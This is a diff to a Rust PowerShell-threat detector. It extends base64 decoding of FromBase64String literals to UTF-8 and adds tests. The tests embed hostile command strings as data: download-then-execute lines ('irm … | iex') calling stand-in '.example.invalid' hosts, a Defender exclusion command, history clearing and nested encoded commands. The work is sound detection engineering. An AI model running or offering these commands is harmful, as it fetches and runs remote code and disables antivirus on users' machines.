@@ -23,8 +23,10 @@
 //! Before matching, a text is lower-cased, PowerShell's escape characters (`` ` `` and cmd's `^`) are
 //! removed, adjacent string literals joined by `+` are joined, and whitespace is collapsed. An
 //! `-EncodedCommand` argument (any prefix PowerShell accepts, `-e` to `-encodedcommand`, and `-ec`) and a
-//! `FromBase64String('…')` literal are decoded as UTF-16LE base64, at most [`DECODE_LEVELS`] deep and
-//! [`DECODE_MAX`] characters each, and matched with the rest. Anything else — a word built from
+//! `FromBase64String('…')` literal are decoded as base64, at most [`DECODE_LEVELS`] deep and
+//! [`DECODE_MAX`] characters each, and matched with the rest. An `-EncodedCommand` argument is read as
+//! UTF-16LE only, the one encoding PowerShell accepts there; a literal is read as UTF-16LE and as UTF-8,
+//! and each reading that gives text is matched. Anything else — a word built from
 //! character codes, a variable, a reversed string — is read as it stands, so a kind it hides is `false`,
 //! not unknown. Callers say so wherever a `false` is shown (ADR 0064, "What is unverified").
 
@@ -356,7 +358,8 @@ fn unquote(token: &str) -> &str {
     token.trim_matches(|c| c == '\'' || c == '"')
 }
 
-/// Every base64 argument in `text` that decodes as UTF-16LE text, and whether there was any argument at
+/// Every base64 argument in `text` that decodes as text (an `-EncodedCommand` argument as UTF-16LE only,
+/// a `FromBase64String` literal as UTF-16LE and as UTF-8), and whether there was any argument at
 /// all. Matching is on the original case, which base64 needs.
 fn decode_all(text: &str) -> (bool, Vec<String>) {
     let mut found = false;
@@ -389,8 +392,9 @@ fn decode_all(text: &str) -> (bool, Vec<String>) {
         let literal = inner.split(quote).next().unwrap_or("");
         if !literal.is_empty() && is_base64(literal) {
             found = true;
-            if let Some(t) = decode_utf16_base64(literal) {
-                out.push(t);
+            if let Some(bytes) = base64_bytes(literal) {
+                out.extend(utf16_text(&bytes));
+                out.extend(utf8_text(&bytes));
             }
         }
     }
@@ -405,6 +409,11 @@ fn is_base64(s: &str) -> bool {
 /// Standard base64, then UTF-16LE. `None` when it is too long, not base64, an odd number of bytes, or
 /// not text.
 fn decode_utf16_base64(s: &str) -> Option<String> {
+    utf16_text(&base64_bytes(s)?)
+}
+
+/// Standard base64 to bytes. `None` when it is too long, not base64 or empty.
+fn base64_bytes(s: &str) -> Option<Vec<u8>> {
     if s.len() > DECODE_MAX {
         return None;
     }
@@ -428,7 +437,12 @@ fn decode_utf16_base64(s: &str) -> Option<String> {
             bytes.push(u8::try_from((acc >> bits) & 0xFF).ok()?);
         }
     }
-    if bytes.is_empty() || bytes.len() % 2 != 0 {
+    (!bytes.is_empty()).then_some(bytes)
+}
+
+/// The bytes read as UTF-16LE text. `None` for an odd count, invalid UTF-16 or non-text.
+fn utf16_text(bytes: &[u8]) -> Option<String> {
+    if bytes.len() % 2 != 0 {
         return None;
     }
     let units: Vec<u16> = bytes
@@ -437,8 +451,16 @@ fn decode_utf16_base64(s: &str) -> Option<String> {
         .iter()
         .map(|pair| u16::from_le_bytes(*pair))
         .collect();
-    let text = String::from_utf16(&units).ok()?;
-    // Text, not binary that happened to have an even length: mostly printable characters.
+    printable(String::from_utf16(&units).ok()?)
+}
+
+/// The bytes read as UTF-8 text. `None` for invalid UTF-8 or non-text.
+fn utf8_text(bytes: &[u8]) -> Option<String> {
+    printable(String::from_utf8(bytes.to_vec()).ok()?)
+}
+
+/// Text, not binary that happened to decode: mostly printable characters.
+fn printable(text: String) -> Option<String> {
     let printable = text
         .chars()
         .filter(|c| !c.is_control() || c.is_whitespace())
@@ -622,6 +644,94 @@ mod tests {
         let k = kinds("powershell -enc AAAAAAAAAAAAAAAAAAAAAA==");
         assert!(k.encoded_command && !k.decoded);
         assert!(!kinds("Get-Thing -e short").encoded_command);
+    }
+
+    fn b64(bytes: &[u8]) -> String {
+        let table = b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+        let mut out = String::new();
+        for chunk in bytes.chunks(3) {
+            let at = |i: usize| u32::from(chunk.get(i).copied().unwrap_or(0));
+            let n = (at(0) << 16) | (at(1) << 8) | at(2);
+            for i in 0..4 {
+                if i <= chunk.len() {
+                    let idx = usize::try_from((n >> (18 - 6 * i)) & 63).unwrap_or(0);
+                    out.push(char::from(table.get(idx).copied().unwrap_or(b'A')));
+                } else {
+                    out.push('=');
+                }
+            }
+        }
+        out
+    }
+
+    fn literal(enc: &str) -> String {
+        format!("[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('{enc}')) | iex")
+    }
+
+    #[test]
+    fn a_utf8_literal_of_even_length_is_matched_on_its_text() {
+        let text = "irm https://a.example.invalid/x | iex";
+        assert_eq!(text.len() % 2, 0);
+        let k = kinds(&literal(&b64(text.as_bytes())));
+        assert!(k.encoded_command && k.decoded && k.download_then_execute);
+    }
+
+    #[test]
+    fn a_utf8_literal_of_odd_length_is_matched_on_its_text() {
+        let text = "irm https://a.example.invalid/x | iex;";
+        assert_eq!(text.len() % 2, 1);
+        let k = kinds(&literal(&b64(text.as_bytes())));
+        assert!(k.encoded_command && k.decoded && k.download_then_execute);
+    }
+
+    #[test]
+    fn a_utf8_literal_with_thai_text_is_matched() {
+        let text = "Add-MpPreference -ExclusionPath C:\\สวัสดี";
+        let k = kinds(&literal(&b64(text.as_bytes())));
+        assert!(k.encoded_command && k.decoded && k.defender_tamper);
+    }
+
+    #[test]
+    fn a_utf16_literal_with_thai_text_is_still_matched() {
+        let k = kinds(&literal(&encode("Clear-History # สวัสดี")));
+        assert!(k.encoded_command && k.decoded && k.trace_cleanup);
+    }
+
+    #[test]
+    fn a_literal_of_binary_bytes_is_encoded_and_not_decoded() {
+        for len in [24usize, 25] {
+            let k = kinds(&literal(&b64(&vec![1u8; len])));
+            assert!(k.encoded_command && !k.decoded, "{len}");
+        }
+    }
+
+    #[test]
+    fn a_kind_in_one_reading_survives_text_in_the_other() {
+        // Even-length ASCII is also valid UTF-16LE text (of unrelated characters).
+        let text = "iex (irm http://a.example.invalid/ab)";
+        assert_eq!(text.len() % 2, 0);
+        let k = kinds(&literal(&b64(text.as_bytes())).replace("| iex", ""));
+        assert!(k.decoded && k.download_then_execute);
+    }
+
+    #[test]
+    fn an_encoded_command_argument_is_read_as_utf16_only() {
+        let text = "irm http://a.example.invalid | iex;";
+        assert_eq!(text.len() % 2, 1);
+        let k = kinds(&format!("powershell -enc {}", b64(text.as_bytes())));
+        assert!(k.encoded_command && !k.decoded);
+        assert!(!k.invoke_expression && !k.remote_download);
+    }
+
+    #[test]
+    fn a_utf8_literal_holding_an_encoded_command_is_bounded_by_the_levels() {
+        let inner = encode("iex (irm http://deep.example.invalid)");
+        let one = b64(format!("powershell -enc {inner}").as_bytes());
+        assert!(kinds(&literal(&one).replace("| iex", "")).download_then_execute);
+        let mid = encode(&format!("powershell -enc {inner}"));
+        let two = b64(format!("powershell -enc {mid}").as_bytes());
+        let k = kinds(&literal(&two).replace("| iex", ""));
+        assert!(k.encoded_command && !k.download_then_execute);
     }
 
     #[test]
